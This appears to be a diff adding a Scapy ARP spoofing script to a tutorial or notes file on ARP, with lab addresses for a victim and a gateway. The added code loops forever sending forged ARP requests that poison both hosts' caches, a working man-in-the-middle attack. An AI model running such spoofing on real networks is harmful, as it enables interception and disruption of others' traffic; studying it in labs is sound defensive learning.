@@ -54,6 +54,36 @@ arp.op = 1
 frame = ether / arp
 sendp(frame)
 
+from scapy.all import *
+
+
+class ARPspoofing(object):
+    def start(self):
+        while True:
+            # send gratuitous arp request to victim
+            send(
+                ARP(
+                    op=1,
+                    psrc="10.10.111.1",
+                    pdst="10.10.111.110",
+                    hwsrc="02:00:95:47:03:01",
+                )
+            )
+            # send gratuitous arp request to a random address which will go to the router
+            send(
+                ARP(
+                    op=1,
+                    psrc="10.10.111.110",
+                    pdst="10.10.111.1",
+                    hwsrc="02:00:95:47:03:01",
+                )
+            )
+
+
+if __name__ == "__main__":
+    spoofing = ARPspoofing()
+    spoofing.start()
+    
 
 ## ARP REPLY
 
